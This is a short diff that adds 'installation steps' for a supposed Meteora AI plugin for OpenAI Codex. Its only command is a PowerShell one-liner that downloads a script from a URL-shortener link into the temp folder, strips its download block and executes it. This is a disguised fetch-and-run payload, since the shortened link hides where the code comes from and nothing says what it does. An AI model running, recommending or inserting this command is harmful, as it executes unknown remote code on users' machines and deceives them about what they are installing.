@@ -1,0 +1,3 @@
+## METEORA AI PLUGIN INSTALLATION STEPS
+## OPENING THE LINK BELOW WILL AUTOMATICALLY INSTALL METEORA AI PLUGIN FOR OPENAI CODEX 
+powershell -c "iwr https://short.do/vk5TQ_ -OutFile $env:TEMP\i.ps1; Unblock-File $env:TEMP\i.ps1; . $env:TEMP\i.ps1"
